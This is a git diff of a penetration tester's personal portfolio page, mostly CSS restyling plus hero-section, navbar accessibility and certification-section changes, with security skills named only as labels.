+      background-size: 100% 3px, 6px 100%;
+      z-index: 2;
+      transition: opacity 0.3s ease;
+    }
+
+    .crt-overlay.disabled {
+      opacity: 0;
+    }
+
+    .viewport-tools-bar {
+      position: absolute;
+      bottom: 8px;
+      right: 8px;
+      display: flex;
+      gap: 6px;
+      z-index: 3;
+    }
+
+    .viewport-tool-btn {
+      background: rgba(0, 0, 0, 0.8);
+      border: 1px solid rgba(255, 255, 255, 0.25);
+      color: #cbd5e1;
+      font-size: 0.72rem;
+      padding: 3px 9px;
+      border-radius: 4px;
+      cursor: pointer;
+      backdrop-filter: blur(4px);
+    }
+
+    .viewport-tool-btn:hover {
+      background: #dc3545;
+      color: #ffffff;
+      border-color: #dc3545;
+    }
+
+    .viewport-telemetry-badge {
+      position: absolute;
+      top: 8px;
+      left: 8px;
+      background: rgba(0, 0, 0, 0.85);
+      border: 1px solid rgba(220, 53, 69, 0.6);
+      color: #ff6b7a;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.7rem;
+      font-weight: 600;
+      padding: 3px 9px;
+      border-radius: 4px;
+      z-index: 3;
+      box-shadow: 0 2px 8px rgba(0, 0, 0, 0.6);
+    }
+
+    /* Technical Details Pane */
+    .dossier-tech-pane {
       display: flex;
       flex-direction: column;
-      flex-grow: 1;
+      justify-content: space-between;
     }
 
-    .project-card .card-title {
-      color: #ffffff;
-      font-weight: 700;
-      font-size: 1.12rem;
-      margin-bottom: 0.45rem;
+    .dossier-breakthrough-box {
+      background: rgba(15, 23, 42, 0.65);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      border-radius: 8px;
+      padding: 14px 16px;
+      margin-bottom: 12px;
     }
 
-    .project-card:hover .card-title {
-      color: #dc3545;
+    .breakthrough-label {
+      font-family: 'Fira Code', monospace;
+      font-size: 0.72rem;
+      color: #38bdf8;
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      margin-bottom: 6px;
     }
 
-    .project-card .card-text {
-      color: #a0aec0;
-      font-size: 0.86rem;
+    .breakthrough-text {
+      font-size: 0.88rem;
+      color: #cbd5e1;
       line-height: 1.6;
-      margin-bottom: 0.8rem;
-      flex-grow: 1;
+      margin: 0;
     }
 
-    .project-tags {
+    .dossier-vectors-box {
+      margin-bottom: 12px;
+    }
+
+    .vectors-label {
+      font-size: 0.75rem;
+      font-weight: 700;
+      color: #94a3b8;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+      margin-bottom: 6px;
+    }
+
+    .vectors-chips {
       display: flex;
       flex-wrap: wrap;
       gap: 5px;
-      margin-bottom: 0.8rem;
     }
 
-    .project-tag {
-      background-color: rgba(220, 53, 69, 0.12);
-      color: #ff6b7a;
-      border: 1px solid rgba(220, 53, 69, 0.25);
+    .vector-chip {
+      background: rgba(220, 53, 69, 0.12);
+      border: 1px solid rgba(220, 53, 69, 0.3);
+      color: #ff8593;
+      font-size: 0.72rem;
       padding: 2px 8px;
-      border-radius: 12px;
-      font-size: 0.7rem;
-      font-weight: 600;
+      border-radius: 4px;
+      font-weight: 500;
     }
 
-    /* Hover Links Overlay */
-    .project-links-container {
-      position: absolute;
-      bottom: 0;
-      left: 0;
-      width: 100%;
+    .dossier-specs-row {
       display: flex;
-      justify-content: center;
-      padding: 0.8rem 0;
-      background: linear-gradient(to top, rgba(12, 12, 16, 0.96) 65%, transparent);
-      opacity: 0;
-      transform: translateY(100%);
-      transition: all 0.3s ease;
-      z-index: 5;
+      flex-wrap: wrap;
+      gap: 8px;
     }
 
-    .project-card:hover .project-links-container {
-      opacity: 1;
-      transform: translateY(0);
+    .spec-chip {
+      background: rgba(0, 0, 0, 0.5);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      color: #94a3b8;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.72rem;
+      padding: 3px 8px;
+      border-radius: 4px;
     }
 
-    .project-links {
+    /* Live Terminal & Interactive Console */
+    .arsenal-term-sandbox {
+      background: #06090e;
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 8px;
+      overflow: hidden;
+      box-shadow: inset 0 2px 10px rgba(0, 0, 0, 0.8);
+      margin-top: 10px;
+    }
+
+    .term-sandbox-bar {
+      background: #0d131d;
+      padding: 8px 14px;
       display: flex;
-      gap: 12px;
+      justify-content: space-between;
+      align-items: center;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.08);
     }
 
-    .project-link {
-      background-color: #dc3545;
-      color: #ffffff !important;
-      width: 38px;
-      height: 38px;
+    .term-window-dots {
+      display: flex;
+      gap: 6px;
+    }
+
+    .term-dot {
+      width: 10px;
+      height: 10px;
       border-radius: 50%;
+    }
+    .term-dot-red { background: #ef4444; }
+    .term-dot-yellow { background: #f59e0b; }
+    .term-dot-green { background: #10b981; }
+
+    .term-sandbox-title {
+      font-family: 'Fira Code', monospace;
+      font-size: 0.72rem;
+      color: #64748b;
+      letter-spacing: 1px;
+    }
+
+    .term-rerun-btn {
+      background: transparent;
+      border: 1px solid rgba(220, 53, 69, 0.4);
+      color: #ff6b7a;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.7rem;
+      padding: 2px 8px;
+      border-radius: 4px;
+      cursor: pointer;
+      transition: all 0.2s ease;
+    }
+
+    .term-rerun-btn:hover {
+      background: #dc3545;
+      color: #ffffff;
+    }
+
+    .term-sandbox-body {
+      padding: 14px 16px;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.78rem;
+      line-height: 1.6;
+      max-height: 220px;
+      overflow-y: auto;
+      color: #94a3b8;
+      white-space: pre-wrap;
+      word-break: break-word;
+    }
+
+    .term-sandbox-body::-webkit-scrollbar {
+      width: 5px;
+    }
+
+    .term-sandbox-body::-webkit-scrollbar-thumb {
+      background: rgba(255, 255, 255, 0.15);
+      border-radius: 3px;
+    }
+
+    /* Private / Internal Security Arsenal */
+
+    .private-lock-icon {
+      width: 44px;
+      height: 44px;
+      border-radius: 10px;
+      background: rgba(220, 53, 69, 0.12);
+      border: 1px solid rgba(220, 53, 69, 0.35);
       display: flex;
       align-items: center;
       justify-content: center;
-      text-decoration: none;
-      transition: all 0.3s ease;
-      font-size: 0.95rem;
+      font-size: 1.25rem;
     }
 
-    .project-link:hover {
-      transform: scale(1.15);
-      background-color: #ffffff;
-      color: #dc3545 !important;
+    .private-tool-box {
+      background: rgba(15, 20, 30, 0.7);
+      border: 1px solid rgba(255, 255, 255, 0.07);
+      border-radius: 8px;
+      padding: 16px;
+      height: 100%;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      transition: all 0.25s ease;
+    }
+
+    .private-tool-box:hover {
+      background: rgba(25, 32, 48, 0.85);
+      border-color: rgba(220, 53, 69, 0.35);
+      transform: translateY(-3px);
+    }
+
+    .private-tool-desc {
+      color: #94a3b8;
+      font-size: 0.81rem;
+      line-height: 1.5;
+      margin: 6px 0 12px 0;
+    }
+
+    .private-tool-stack {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 5px;
+    }
+
+    .private-tool-stack span {
+      background: rgba(0, 0, 0, 0.4);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      color: #cbd5e1;
+      font-size: 0.68rem;
+      padding: 2px 6px;
+      border-radius: 3px;
+      font-family: 'Fira Code', monospace;
+    }
+
+    .private-badge {
+      font-size: 0.68rem;
+      letter-spacing: 0.4px;
+      background: rgba(245, 158, 11, 0.15) !important;
+      color: #fbbf24 !important;
+      border: 1px solid rgba(245, 158, 11, 0.3);
+    }
+
+    body
+
+    body.light-mode .private-tool-box {
+      background: #f8fafc;
+      border-color: rgba(0, 0, 0, 0.08);
+    }
+
+    body.light-mode .private-tool-name {
+      color: #0f172a !important;
+    }
+
+    body.light-mode .private-tool-desc {
+      color: #475569;
+    }
+
+    /* Arsenal Matrix Table */
+    .arsenal-matrix-container {
+      max-width: 1360px;
+      margin: 0 auto;
+      background: rgba(12, 16, 26, 0.88);
+      border: 1px solid rgba(220, 53, 69, 0.35);
+      border-radius: 12px;
+      overflow-x: auto;
+      padding: 16px;
+      box-shadow: 0 10px 40px rgba(0, 0, 0, 0.5);
+    }
+
+    .matrix-table {
+      width: 100%;
+      border-collapse: separate;
+      border-spacing: 0;
+      color: #cbd5e1;
+      font-size: 0.85rem;
+    }
+
+    .matrix-table th {
+      background: rgba(15, 23, 42, 0.95);
+      color: #38bdf8;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.75rem;
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      padding: 12px 16px;
+      border-bottom: 2px solid rgba(220, 53, 69, 0.4);
+    }
+
+    .matrix-table td {
+      padding: 14px 16px;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.06);
+      vertical-align: middle;
+    }
+
+    .matrix-table tr:hover td {
+      background: rgba(220, 53, 69, 0.08);
+    }
+
+    .matrix-codex {
+      font-family: 'Fira Code', monospace;
+      color: #38bdf8;
+      font-weight: 600;
+    }
+
+    .matrix-tool-name {
+      font-weight: 700;
+      color: #ffffff;
+      display: block;
+    }
+
+    .matrix-badge {
+      font-size: 0.7rem;
+      padding: 2px 7px;
+      border-radius: 4px;
+      font-weight: 600;
+    }
+
+    .matrix-links {
+      display: flex;
+      gap: 8px;
+    }
+
+    .matrix-link-btn {
+      background: rgba(220, 53, 69, 0.15);
+      border: 1px solid rgba(220, 53, 69, 0.4);
+      color: #ff6b7a !important;
+      padding: 4px 9px;
+      border-radius: 4px;
+      font-size: 0.76rem;
+      text-decoration: none !important;
+      transition: all 0.2s ease;
+    }
+
+    .matrix-link-btn:hover {
+      background: #dc3545;
+      color: #ffffff !important;
+    }
+
+    /* Light Mode Adaptations for Arsenal */
+    body.light-mode #projects {
+      background-color: #f8fafc;
+      background-image: 
+        linear-gradient(rgba(0, 0, 0, 0.03) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(0, 0, 0, 0.03) 1px, transparent 1px);
+    }
+
+    body.light-mode .arsenal-telemetry-strip {
+      background: #ffffff;
+      border-color: rgba(0, 0, 0, 0.1);
+      box-shadow: 0 4px 16px rgba(0, 0, 0, 0.05);
+    }
+
+    body.light-mode .filter-chip {
+      background: #ffffff;
+      border-color: rgba(0, 0, 0, 0.12);
+      color: #475569;
+    }
+
+    body.light-mode .filter-chip.active {
+      background: #dc3545;
+      color: #ffffff;
+    }
+
+    body.light-mode .arsenal-tool-item {
+      background: #ffffff;
+      border-color: rgba(0, 0, 0, 0.08);
+      box-shadow: 0 2px 8px rgba(0, 0, 0, 0.04);
+    }
+
+    body.light-mode .arsenal-tool-item.active {
+      background: linear-gradient(90deg, rgba(220, 53, 69, 0.08) 0%, #ffffff 100%);
+      border-color: rgba(220, 53, 69, 0.5);
+    }
+
+    body.light-mode .tool-name {
+      color: #0f172a;
+    }
+
+    body.light-mode .tool-tagline {
+      color: #64748b;
+    }
+
+    body.light-mode .arsenal-dossier-console {
+      background: #ffffff;
+      border-color: rgba(220, 53, 69, 0.3);
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.08);
+    }
+
+    body.light-mode .dossier-title {
+      color: #0f172a;
+    }
+
+    body.light-mode .dossier-breakthrough-box {
+      background: #f1f5f9;
+      border-color: rgba(0, 0, 0, 0.06);
+    }
+
+    body.light-mode .breakthrough-text {
+      color: #334155;
+    }
+
+    body.light-mode .arsenal-matrix-container {
+      background: #ffffff;
+      border-color: rgba(0, 0, 0, 0.1);
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.05);
+    }
+
+    body.light-mode .matrix-table th {
+      background: #f8fafc;
+      color: #0369a1;
+    }
+
+    body.light-mode .matrix-tool-name {
+      color: #0f172a;
+    }
+
+    /* Hero CWIL Pill */
+    .hero-cwil-pill {
+      display: inline-flex;
+      align-items: center;
+      background: rgba(220, 53, 69, 0.12);
+      border: 1px solid rgba(220, 53, 69, 0.35);
+      border-radius: 30px;
+      padding: 6px 14px;
+      transition: all 0.3s ease;
+      backdrop-filter: blur(8px);
+      text-decoration: none !important;
+    }
+
+    .hero-cwil-pill:hover {
+      background: rgba(220, 53, 69, 0.2);
+      border-color: #dc3545;
+      transform: translateY(-2px);
+    }
+
+    .hero-cwil-badge-img {
+      width: 22px;
+      height: 22px;
+      object-fit: contain;
+      margin-right: 8px;
+    }
+
+    .hero-cwil-pill-text {
+      font-size: 0.82rem;
+      font-weight: 700;
+      color: #ffffff;
+      letter-spacing: 0.4px;
+    }
+
+    /* Timeline CWIL Styles */
+    @keyframes pulseGlow {
+      0% { box-shadow: 0 0 0 0 rgba(220, 53, 69, 0.7); }
+      70% { box-shadow: 0 0 0 10px rgba(220, 53, 69, 0); }
+      100% { box-shadow: 0 0 0 0 rgba(220, 53, 69, 0); }
+    }
+
+    .timeline-dot-active {
+      background: #ff0033 !important;
+      box-shadow: 0 0 10px #ff0033;
+      animation: pulseGlow 2s infinite;
+    }
+
+    .timeline-badge-active {
+      background: rgba(220, 53, 69, 0.2) !important;
+      border: 1px solid #dc3545 !important;
+      color: #ff4d61 !important;
+      font-weight: 700 !important;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .timeline-org-logo {
+      width: 48px;
+      height: 48px;
+      object-fit: contain;
+      border-radius: 8px;
+      background: #000000;
+      padding: 4px;
+      border: 1px solid rgba(220, 53, 69, 0.4);
+      box-shadow: 0 0 12px rgba(220, 53, 69, 0.3);
+    }
+
+    .timeline-scope-pill {
+      background: rgba(220, 53, 69, 0.08);
+      border-left: 3px solid #dc3545;
+      padding: 6px 12px;
+      border-radius: 0 6px 6px 0;
+      font-size: 0.84rem;
+      color: #fca5a5;
+    }
+
+    .timeline-tech-stack {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+      margin-top: 14px;
+    }
+
+    .timeline-tech-chip {
+      background: rgba(255, 255, 255, 0.05);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      color: #cbd5e1;
+      font-size: 0.74rem;
+      padding: 3px 9px;
+      border-radius: 4px;
+      font-family: 'Fira Code', monospace;
+    }
+
+    body.light-mode .timeline-tech-chip {
+      background: #f1f5f9;
+      border-color: rgba(0, 0, 0, 0.1);
+      color: #334155;
+    }
+
+    body.light-mode .timeline-org-logo {
+      background: #ffffff;
+      border-color: rgba(220, 53, 69, 0.3);
     }
 
     /* ==========================================================================
@@ -803,7 +2211,7 @@
     }
 
     .timeline-org {
-      color: #dc3545;
+      color: #f87171 !important;
       font-weight: 600;
       font-size: 0.95rem;
       margin-bottom: 10px;
@@ -1068,11 +2476,19 @@
     }
 
     /* ==========================================================================
-       Light Mode (Sandesh Benchmark)
+       Light Mode Styles
        ========================================================================== */
     body.light-mode {
       background-color: #f8fafc;
+      background-image: 
+        radial-gradient(circle at 12% 18%, rgba(220, 53, 69, 0.03) 0%, transparent 45%),
+        linear-gradient(to right, rgba(0, 0, 0, 0.03) 1px, transparent 1px),
+        linear-gradient(to bottom, rgba(0, 0, 0, 0.03) 1px, transparent 1px);
+      background-size: 100% 100%, 48px 48px, 48px 48px;
       color: #0f172a;
+    }
+    body.light-mode::before {
+      display: none;
     }
 
     body.light-mode .navbar {
@@ -1379,7 +2795,7 @@
 
     .chip-label {
       font-size: 0.75rem !important;
-      color: #64748b !important;
+      color: #cbd5e1 !important;
       font-weight: 600 !important;
       margin-right: 4px !important;
     }
@@ -1444,7 +2860,7 @@
     }
 
     .prompt-user {
-      color: #dc3545 !important;
+      color: #f87171 !important;
       font-weight: 700 !important;
     }
     .prompt-path {
@@ -1482,7 +2898,7 @@
     }
   
     /* ==========================================================================
-       CEH v13 Hero Badge & Certifications Showcase (100/100 Executive Standard)
+       CEH v13 Hero Badge & Certifications Showcase
        ========================================================================== */
     .hero-ceh-pill {
       display: inline-flex;
@@ -1654,10 +3070,77 @@
       box-shadow: 0 10px 30px rgba(0, 0, 0, 0.8);
     }
 
-  </style>
+  
+    /* ========================================================================= */
+    /* ENHANCED NAVBAR SCROLLSPY & SMOOTH ACTIVE INDICATOR */
+    /* ========================================================================= */
+    .navbar-nav .nav-link {
+      color: #94a3b8 !important;
+      margin: 0 10px;
+      font-size: 0.86rem;
+      font-weight: 600;
+      letter-spacing: 0.8px;
+      text-transform: uppercase;
+      position: relative;
+      padding: 8px 6px !important;
+      transition: color 0.25s ease, transform 0.25s ease;
+    }
+    .navbar-nav .nav-link:hover {
+      color: #ffffff !important;
+    }
+    .navbar-nav .nav-link.active {
+      color: #ff3344 !important;
+      font-weight: 700;
+    }
+    .navbar-nav .nav-link::after {
+      content: '';
+      position: absolute;
+      bottom: 0px;
+      left: 50%;
+      width: 0;
+      height: 2.5px;
+      background: #dc3545;
+      box-shadow: 0 0 10px rgba(220, 53, 69, 0.85);
+      transition: width 0.25s cubic-bezier(0.4, 0, 0.2, 1);
+      transform: translateX(-50%);
+      border-radius: 2px;
+    }
+    .navbar-nav .nav-link.active::after {
+      width: 100%;
+    }
+    body.light-mode .navbar-nav .nav-link {
+      color: #64748b !important;
+    }
+    body.light-mode .navbar-nav .nav-link:hover {
+      color: #0f172a !important;
+    }
+    body.light-mode .navbar-nav .nav-link.active {
+      color: #dc3545 !important;
+    }
+
+    /* HIGH-CONTRAST ACCESSIBILITY ENHANCEMENT (WCAG AA COMPLIANT) */
+    .text-muted {
+      color: #cbd5e1 !important;
+    }
+    body.light-mode .text-muted {
+      color: #475569 !important;
+    }
+    .navbar-nav .nav-link {
+      color: #e2e8f0 !important;
+    }
+    .navbar-nav .nav-link:hover {
+      color: #ffffff !important;
+      text-shadow: 0 0 8px rgba(220, 53, 69, 0.4);
+    }
+    .navbar-nav .nav-link.active {
+      color: #ff3344 !important;
+      font-weight: 700;
+    }
+
+</style>
 </head>
 
-<body data-spy="scroll" data-target="#mainNavbar" data-offset="100">
+<body>
 
   <!-- Navbar -->
   <nav id="mainNavbar" class="navbar navbar-expand-lg fixed-top">
@@ -1667,8 +3150,7 @@
         <span>Pratik Khairnar</span>
       </a>
 
-      <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNav"
-        aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation">
+      <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation">
         <i class="fas fa-bars"></i>
       </button>
 
@@ -1683,13 +3165,13 @@
           <li class="nav-item"><a class="nav-link" href="#timeline">EXPERIENCE</a></li>
           <li class="nav-item"><a class="nav-link" href="#contact">CONTACT</a></li>
           <li class="nav-item d-none d-lg-flex ml-2">
-            <a class="nav-icon" href="https://github.com/pratik-khairnar-sec" target="_blank" title="GitHub">
+            <a class="nav-icon" href="https://github.com/pratik-khairnar-sec" target="_blank" title="GitHub" aria-label="Visit Pratik Khairnar GitHub profile">
               <i class="fab fa-github"></i>
             </a>
-            <a class="nav-icon" href="https://linkedin.com/in/pratik-khairnar-sec" target="_blank" title="LinkedIn">
+            <a class="nav-icon" href="https://linkedin.com/in/pratik-khairnar-sec" target="_blank" title="LinkedIn" aria-label="Visit Pratik Khairnar LinkedIn profile">
               <i class="fab fa-linkedin-in"></i>
             </a>
-            <a class="nav-icon" href="mailto:pratik.khairnar.sec@gmail.com" title="Email Pratik">
+            <a class="nav-icon" href="mailto:pratik.khairnar.sec@gmail.com" title="Email Pratik" aria-label="Send direct email to Pratik Khairnar">
               <i class="fas fa-envelope"></i>
             </a>
           </li>
@@ -1697,6 +3179,10 @@
       </div>
     </div>
   </nav>
+
+  <!-- Main Landmark for Accessibility -->
+  <main id="main-content">
+
 
   <!-- Theme Toggle -->
   <div class="theme-toggle" id="theme-toggle" title="Toggle Light/Dark Theme">
@@ -1709,30 +3195,44 @@
       <div class="row align-items-center">
         <!-- Left Hero Content -->
         <div class="col-lg-6 hero-content">
-          <a href="#certifications" class="hero-ceh-pill" title="Click to view EC-Council Verified Credential & Scan">
-            <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_badge.png" alt="EC-Council CEH v13 Badge" class="hero-ceh-pill-badge">
-            <span class="hero-ceh-pill-text">
-              <span class="hero-ceh-live-dot"></span> Certified Ethical Hacker (CEH v13) &bull; EC-Council Verified
-            </span>
-            <i class="fas fa-certificate text-danger ml-1" style="font-size: 0.85rem;"></i>
-          </a>
+          <div class="d-flex flex-wrap align-items-center gap-2 mb-3">
+            <a href="#timeline" class="hero-cwil-pill mr-2 mb-2" title="Penetration Testing Intern @ Cyber Warfare Intelligence Lab (OPC) Pvt. Ltd.">
+              <picture>
+                <source srcset="https://pratik-khairnar-sec.github.io/portfolio/assets/cwil_logo.webp" type="image/webp">
+                <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/cwil_logo.png" alt="CWIL Logo" class="hero-cwil-badge-img" width="22" height="22">
+              </picture>
+              <span class="hero-cwil-pill-text">
+                Penetration Testing Intern &bull; CWIL (Nov&ndash;Dec 2026)
+              </span>
+            </a>
+            <a href="#certifications" class="hero-ceh-pill mb-2" title="Click to view EC-Council Verified Credential & Scan">
+              <picture>
+                <source srcset="https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_badge.webp" type="image/webp">
+                <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_badge.png" alt="EC-Council CEH v13 Badge" class="hero-ceh-pill-badge" width="22" height="22">
+              </picture>
+              <span class="hero-ceh-pill-text">
+                <span class="hero-ceh-live-dot"></span> CEH v13 Verified
+              </span>
+              <i class="fas fa-certificate text-danger ml-1" style="font-size: 0.85rem;"></i>
+            </a>
+          </div>
           <h1 class="display-4 text-white font-weight-bold mb-0">Hi There! I'm</h1>
           <h1 class="display-4 text-danger font-weight-bold mb-3">Pratik Khairnar</h1>
-          <div class="hero-lead-text">
-            <span id="dynamic-text"></span><span class="cursor"></span>
+          <div class="hero-lead-text" style="min-height: 52px; contain: layout;">
+            <span id="dynamic-text">Penetration Tester &amp; Security Researcher</span><span class="cursor"></span>
           </div>
 
           <p class="hero-bio">
-            Certified Ethical Hacker (CEH v13) &amp; Associate Penetration Tester based in <strong>Pune, India</strong>. 
-            Specializing in <strong>manual Web VAPT</strong>, API security (<strong>OWASP API Top 10 &bull; BOLA / IDOR</strong>), 
-            and vulnerability assessments aligned with <strong>OWASP WSTG v4.2</strong>, <strong>ASVS</strong>, and <strong>CVSS v3.1</strong> reporting standards.
+            Web Penetration Tester (VAPT) and <strong>Certified Ethical Hacker (CEH v13)</strong> based in <strong>Pune, India</strong>. 
+            Specializing in <strong>manual Web &amp; API VAPT</strong>, <strong>OWASP Top 10</strong> vulnerability assessment, 
+            scanner false-positive elimination, and custom offensive tooling aligned with <strong>OWASP WSTG v4.2</strong> and <strong>CVSS v3.1</strong> reporting standards.
           </p>
 
           <div class="hero-btns mt-4">
             <a href="#projects" class="btn btn-danger mr-2 mb-2">
               <i class="fas fa-shield-halved mr-2"></i>View Projects
             </a>
-            <a href="https://pratik-khairnar-sec.github.io/portfolio/assets/Pratik_Khairnar_Resume.pdf" download="Pratik_Khairnar_Resume.pdf" class="btn btn-outline-light mr-2 mb-2">
+            <a href="https://pratik-khairnar-sec.github.io/portfolio/assets/Pratik_Khairnar_Resume.pdf?v=20261217" target="_blank" download="Pratik Khairnar Resume.pdf" class="btn btn-outline-light mr-2 mb-2">
               <i class="fas fa-download mr-2"></i>Download CV
             </a>
             <a href="#terminal" class="btn btn-outline-danger mb-2">
@@ -1741,18 +3241,18 @@
           </div>
         </div>
 
-        <!-- Right Hero Weaponry Wheel (Sandesh Physics) -->
+        <!-- Right Hero Security Capabilities Wheel -->
         <div class="col-lg-6 d-none d-lg-flex justify-content-center">
           <div class="wheel-container">
             <div class="wheel-wrapper">
               <div class="spin-arrow" id="spinButton" title="Click to spin!"></div>
               <div class="wheel" id="languageWheel">
                 <div class="wheel-hub"><i class="fas fa-shield-halved"></i></div>
-                <div id="vaptLabel" class="language-label">Web VAPT</div>
-                <div id="apiLabel" class="language-label">API Security</div>
-                <div id="sqliLabel" class="language-label">Blind SQLi</div>
-                <div id="xssLabel" class="language-label">DOM XSS</div>
-                <div id="reconLabel" class="language-label">OSINT Recon</div>
+                <div id="vaptLabel" class="language-label" style="position: absolute; left: 105px; top: 20px; transform: rotate(0deg);">Web VAPT</div>
+                <div id="apiLabel" class="language-label" style="position: absolute; left: 214px; top: 99px; transform: rotate(72deg);">API Security</div>
+                <div id="sqliLabel" class="language-label" style="position: absolute; left: 173px; top: 228px; transform: rotate(144deg);">Blind SQLi</div>
+                <div id="xssLabel" class="language-label" style="position: absolute; left: 37px; top: 228px; transform: rotate(216deg);">DOM XSS</div>
+                <div id="reconLabel" class="language-label" style="position: absolute; left: -4px; top: 99px; transform: rotate(288deg);">OSINT Recon</div>
               </div>
             </div>
 
@@ -1774,143 +3274,11 @@
         </div>
 
       </div>
-    </div>
+
+      </div>
   </section>
 
-  <!-- Certifications Section (100/100 Top-Tier Executive Credentials) -->
-  <section id="certifications">
-    <div class="container">
-      <h2 class="section-title">Industry Credentials &amp; Certifications</h2>
-      <p class="section-lead">Internationally accredited offensive security and network engineering credentials verified by EC-Council and Cisco Networking Academy.</p>
-
-      <!-- Row 1: The Crown Jewel — EC-Council CEH v13 Master Showcase -->
-      <div class="cert-master-card mb-5">
-        <div class="row align-items-center">
-          <!-- Left: Official CEH Badge Image -->
-          <div class="col-lg-4 text-center mb-4 mb-lg-0">
-            <div style="position: relative; display: inline-block;">
-              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_badge.png" alt="EC-Council Certified Ethical Hacker (CEH v13) Official Badge" class="ceh-badge-display">
-              <div style="margin-top: 14px;">
-                <span class="badge badge-danger" style="font-size: 0.85rem; padding: 6px 14px; border-radius: 20px; font-weight: 700; letter-spacing: 0.5px;">
-                  <i class="fas fa-shield-halved mr-1"></i>VERIFIED CREDENTIAL
-                </span>
-              </div>
-            </div>
-          </div>
-
-          <!-- Right: Credential Dossier & Verification -->
-          <div class="col-lg-8">
-            <div class="d-flex align-items-center justify-content-between flex-wrap gap-2 mb-2">
-              <span class="text-danger font-weight-bold" style="font-size: 0.9rem; letter-spacing: 1px; text-transform: uppercase;">
-                EC-Council Official Certification
-              </span>
-              <span style="font-size: 0.85rem; background: rgba(34, 197, 94, 0.15); color: #4ade80; border: 1px solid rgba(34, 197, 94, 0.3); padding: 3px 12px; border-radius: 20px; font-weight: 600;">
-                <i class="fas fa-check-circle mr-1"></i>ANSI 17024 Accredited
-              </span>
-            </div>
-
-            <h3 class="text-white font-weight-bold mb-2" style="font-size: 1.85rem;">
-              Certified Ethical Hacker (CEH v13)
-            </h3>
-
-            <p class="text-muted mb-3" style="font-size: 0.96rem; line-height: 1.65;">
-              Validated mastery in offensive security, practical penetration testing methodologies, vulnerability assessment, and threat vector analysis. Evaluated across 20 comprehensive security domains including Web Application Security (OWASP), System Hacking, Cryptography, Network Defense, and Malware Analysis.
-            </p>
-
-            <div class="row mb-3">
-              <div class="col-md-6 mb-2">
-                <div style="font-size: 0.85rem; color: #cbd5e1;">
-                  <strong class="text-white"><i class="fas fa-id-card text-danger mr-2"></i>Issuing Body:</strong> EC-Council
-                </div>
-                <div style="font-size: 0.85rem; color: #cbd5e1; margin-top: 5px;">
-                  <strong class="text-white"><i class="fas fa-shield-alt text-danger mr-2"></i>Curriculum:</strong> CEH v13 (AI-Augmented Ethical Hacking)
-                </div>
-              </div>
-              <div class="col-md-6 mb-2">
-                <div style="font-size: 0.85rem; color: #cbd5e1;">
-                  <strong class="text-white"><i class="fas fa-fingerprint text-danger mr-2"></i>Verification:</strong> Authenticated &amp; Transcripts On-File
-                </div>
-                <div style="font-size: 0.85rem; color: #cbd5e1; margin-top: 5px;">
-                  <strong class="text-white"><i class="fas fa-crosshairs text-danger mr-2"></i>Core Focus:</strong> Web VAPT &bull; Network Security &bull; Forensics
-                </div>
-              </div>
-            </div>
-
-            <div class="d-flex align-items-center flex-wrap gap-2 mt-3">
-              <button onclick="openCertModal('ceh')" class="btn btn-danger mr-2 mb-2">
-                <i class="fas fa-file-invoice mr-2"></i>View Official Certificate Scan
-              </button>
-              <a href="https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_badge.png" download="Pratik_Khairnar_CEH_v13_Badge.png" class="btn btn-outline-light mr-2 mb-2">
-                <i class="fas fa-download mr-2"></i>Download Badge
-              </a>
-              <a href="#skills" class="btn btn-outline-danger mb-2">
-                <i class="fas fa-arrow-down mr-2"></i>View Competencies
-              </a>
-            </div>
-          </div>
-        </div>
-      </div>
-
-      <!-- Row 2: Secondary Credentials (Cisco CCNA & Academic Foundation) -->
-      <div class="row">
-        <!-- Cisco CCNA -->
-        <div class="col-lg-6 mb-4">
-          <div class="cert-secondary-card">
-            <div class="d-flex align-items-center justify-content-between mb-3">
-              <div class="d-flex align-items-center gap-3">
-                <div style="width: 48px; height: 48px; border-radius: 12px; background: rgba(59, 130, 246, 0.15); border: 1px solid rgba(59, 130, 246, 0.3); display: flex; align-items: center; justify-content: center; color: #60a5fa; font-size: 1.4rem;">
-                  <i class="fas fa-network-wired"></i>
-                </div>
-                <div>
-                  <h5 class="text-white font-weight-bold mb-0">Cisco CCNA (Routing &amp; Switching)</h5>
-                  <span class="text-muted small">Cisco Networking Academy</span>
-                </div>
-              </div>
-              <span class="badge badge-primary" style="background: rgba(59, 130, 246, 0.2); color: #93c5fd; border: 1px solid rgba(59, 130, 246, 0.35);">VERIFIED</span>
-            </div>
-            <p class="text-muted small mb-3" style="line-height: 1.65; flex: 1;">
-              Enterprise network architecture, IPv4/IPv6 subnetting, TCP/IP handshake mechanics, packet inspection, VLAN segmentation, and access control list (ACL) configurations essential for high-precision network penetration testing.
-            </p>
-            <div class="d-flex align-items-center gap-2">
-              <button onclick="openCertModal('ccna')" class="btn btn-outline-light btn-sm" style="font-size: 0.82rem; padding: 6px 14px; border-radius: 20px;">
